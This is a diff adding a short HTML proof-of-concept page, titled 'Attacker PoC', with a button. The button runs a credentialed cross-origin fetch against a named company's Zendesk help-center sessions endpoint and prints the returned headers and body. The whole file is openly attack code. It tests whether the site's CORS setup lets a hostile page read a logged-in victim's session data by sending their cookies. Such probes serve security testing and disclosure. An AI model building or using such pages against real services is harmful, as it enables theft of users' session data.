@@ -1,0 +1,24 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>Attacker PoC</title></head>
+<body>
+<h3>Attacker test page</h3>
+<button id="run">Run fetch to target</button>
+<pre id="out"></pre>
+<script>
+document.getElementById('run').onclick = async () => {
+  const out = document.getElementById('out');
+  try {
+    const r = await fetch('https://redoxengine.zendesk.com/api/v2/help_center/sessions.json', {
+      method: 'GET',
+      credentials: 'include' // important to include cookies
+    });
+    const text = await r.text();
+    out.textContent = `Status: ${r.status}\nHeaders:\n${[...r.headers].map(h=>h.join(': ')).join('\n')}\n\nBody:\n${text}`;
+  } catch (e) {
+    out.textContent = 'Fetch blocked or error: ' + e;
+  }
+};
+</script>
+</body>
+</html>
